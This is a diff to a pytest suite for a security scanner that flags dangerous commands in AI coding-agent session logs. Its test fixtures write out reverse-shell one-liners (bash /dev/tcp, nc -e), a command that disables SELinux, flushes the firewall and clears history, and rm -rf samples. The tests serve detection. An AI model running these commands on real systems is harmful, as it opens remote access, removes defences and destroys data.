@@ -48,31 +48,42 @@ class TestClassification:
             "new_skill", "skill_chain", "skill_install",
         })
 
-    @pytest.mark.parametrize("cls", [
-        privilege.PrivilegeEscalationDetector,
-        privilege.DangerousCommandDetector,
-        privilege.MassFileOperationDetector,
-        privilege.SensitiveDirectoryAccessDetector,
-        credentials.CredentialAccessDetector,
-        network.NetworkAnomalyDetector,
-        network.UndeclaredEgressDetector,
-        supply_chain.SkillNetworkActivityDetector,
-        supply_chain.NewSkillExecutionDetector,
-        supply_chain.SkillChainDetector,
-        supply_chain.SkillInstallDetector,
+    @pytest.mark.parametrize(("cls", "classes"), [
+        # Every privilege detector, and every other detector with a risk signal.
+        (privilege.PrivilegeEscalationDetector, {"privilege_escalation": "risk"}),
+        (privilege.DangerousCommandDetector,
+         {"dangerous_command": "risk", "takeover_command": "compromise"}),
+        (privilege.MassFileOperationDetector, {"mass_delete": "risk", "mass_overwrite": "risk"}),
+        (privilege.SensitiveDirectoryAccessDetector, {"sensitive_directory": "risk"}),
+        (credentials.CredentialAccessDetector, {"credential_access": "risk"}),
+        (network.NetworkAnomalyDetector,
+         {"suspicious_host": "risk", "suspicious_port": "risk", "data_upload": "risk"}),
+        (network.UndeclaredEgressDetector, {"undeclared_egress": "risk"}),
+        (supply_chain.SkillNetworkActivityDetector, {"skill_network": "risk"}),
+        (supply_chain.NewSkillExecutionDetector, {"new_skill": "risk"}),
+        (supply_chain.SkillChainDetector, {"skill_chain": "risk"}),
+        (supply_chain.SkillInstallDetector, {"skill_install": "risk"}),
     ])
-    def test_every_signal_of_a_risk_detector_is_listed(self, cls):
-        """A risk-class detector that starts emitting a new signal must be
-        classified on purpose (unlisted would silently be compromise class)."""
+    def test_every_signal_is_classified_on_purpose(self, cls, classes):
+        """A detector that starts emitting a new signal must be classified
+        here on purpose (unlisted would silently be compromise class)."""
         signals = set(re.findall(r'signal="([a-z_]+)"', inspect.getsource(cls)))
-        assert signals, cls
-        assert signals <= SECURITY_RISK_ONLY_SIGNALS, signals - SECURITY_RISK_ONLY_SIGNALS
+        assert signals == set(classes), signals ^ set(classes)
+        for signal, cls_name in classes.items():
+            assert (signal in SECURITY_RISK_ONLY_SIGNALS) == (cls_name == "risk"), signal
+
+    def test_privilege_module_signals_are_all_covered(self):
+        """Every signal literal in privilege.py belongs to a test row above."""
+        found = set(re.findall(r'signal="([a-z_]+)"', inspect.getsource(privilege)))
+        assert found == {"privilege_escalation", "dangerous_command", "takeover_command",
+                         "mass_delete", "mass_overwrite", "sensitive_directory"}
 
     @pytest.mark.parametrize("signal", [
         "prompt_injection", "hidden_instruction", "indirect_injection",
         "secret_in_output", "secret_in_command", "secret_leak", "credential_exfil",
         "exfil_pattern", "large_outgoing", "c2_beacon", "repeated_beacon", "dns_exfil",
-        "malicious_skill", "skill_credential_access", "some_future_signal",
+        "malicious_skill", "skill_credential_access", "takeover_command",
+        "some_future_signal",
     ])
     def test_compromise_class_signals_are_not_listed(self, signal):
         assert signal not in SECURITY_RISK_ONLY_SIGNALS
@@ -157,3 +168,73 @@ class TestCliKeepsFullSeverity:
         assert ("credential_exfil", "critical") in {
             (w["signal"], w["severity"]) for w in data["warnings"]
         }
+
+
+def _bash_log(path: Path, commands: list[str]) -> Path:
+    lines = []
+    for i, cmd in enumerate(commands):
+        use = {"type": "tool_use", "id": f"toolu_{i}", "name": "Bash", "input": {"command": cmd}}
+        res = {"type": "tool_result", "tool_use_id": f"toolu_{i}", "content": "ok",
+               "is_error": False}
+        common = {"cwd": "/tmp/p", "sessionId": "s"}
+        lines.append({"type": "assistant", "timestamp": f"2026-10-26T10:00:{2 * i:02d}Z",
+                      "message": {"id": f"m{i}", "model": "claude-sonnet-4-5-20250929",
+                                  "content": [use]}, **common})
+        lines.append({"type": "user", "timestamp": f"2026-10-26T10:00:{2 * i + 1:02d}Z",
+                      "message": {"role": "user", "content": [res]}, **common})
+    path.write_text("".join(json.dumps(x) + "\n" for x in lines), encoding="utf-8")
+    return path
+
+
+def _scan(log: Path) -> tuple[int, dict]:
+    res = CliRunner().invoke(cli, ["security-scan", "--json", "--log", str(log)])
+    return res.exit_code, json.loads(res.output)
+
+
+TAKEOVER_COMMANDS = [
+    "bash -i >& /dev/tcp/10.0.0.5/4444 0>&1",
+    "nc -e /bin/sh h 4444",
+    "python -c 'import socket;s=socket.socket();s.connect((\"h\",1))'",
+    "setenforce 0 && iptables -F && history -c",
+]
+
+
+class TestTakeoverCommands:
+    """Remote shells, listeners, log wiping and disabling security are not
+    capped: on their own they make a session compromised."""
+
+    @pytest.mark.parametrize("command", TAKEOVER_COMMANDS)
+    def test_takeover_is_compromised(self, tmp_path, command):
+        code, data = _scan(_bash_log(tmp_path / "s.jsonl", [command]))
+        assert code == 2, data
+        assert data["status"] == "compromised"
+        assert ("takeover_command", "critical") in {
+            (w["signal"], w["severity"]) for w in data["warnings"]
+        }
+        assert "dangerous_command" not in {w["signal"] for w in data["warnings"]}
+
+    @pytest.mark.parametrize("commands", [["rm -rf /tmp/x"], ["sudo rm -rf /tmp"]])
+    def test_destructive_alone_is_at_risk(self, tmp_path, commands):
+        code, data = _scan(_bash_log(tmp_path / "s.jsonl", commands))
+        assert code == 1, data
+        assert data["status"] == "at_risk"
+        assert "takeover_command" not in {w["signal"] for w in data["warnings"]}
+        assert ("dangerous_command", "critical") in {
+            (w["signal"], w["severity"]) for w in data["warnings"]
+        }
+
+    def test_earlier_rm_rf_does_not_hide_a_reverse_shell(self, tmp_path):
+        """Both are reported: the first destructive command in the window must
+        not mask a takeover command after it."""
+        code, data = _scan(_bash_log(tmp_path / "s.jsonl", [
+            "rm -rf /tmp/build", "ls", "bash -i >& /dev/tcp/10.0.0.5/4444 0>&1",
+        ]))
+        assert code == 2, data
+        signals = {w["signal"] for w in data["warnings"]}
+        assert {"dangerous_command", "takeover_command"} <= signals
+
+    def test_detection_set_is_unchanged(self):
+        """Same regexes as before the split, in the same order."""
+        d = privilege.DangerousCommandDetector
+        assert d.DANGEROUS_PATTERNS == d.DESTRUCTIVE_COMMAND_PATTERNS + d.TAKEOVER_PATTERNS
+        assert len(d.DANGEROUS_PATTERNS) == len(set(d.DANGEROUS_PATTERNS))
